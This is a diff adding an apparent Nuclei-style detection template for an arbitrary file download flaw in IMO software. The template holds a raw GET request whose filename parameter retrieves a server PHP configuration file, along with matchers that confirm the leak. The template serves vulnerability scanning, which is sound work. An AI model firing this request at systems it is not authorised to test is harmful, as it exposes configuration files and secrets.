@@ -1,0 +1,32 @@
+id: imo-file-download
+info:
+  name: IMO - Arbitrary File Download
+  severity: high
+  tags:
+  - imo
+  - file-download
+  - vuln
+requests:
+- raw:
+  - 'GET /file/Placard/upload/Imo_DownLoadUI.php?cid=1&uid=1&type=1&filename=/OpenPlatform/config/kdBind.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <?php
+    - $bindInfo = array
+  - type: word
+    part: header
+    condition: and
+    words:
+    - application/octet-stream
+    - filename=/home/www
+  - type: status
+    status:
+    - 200
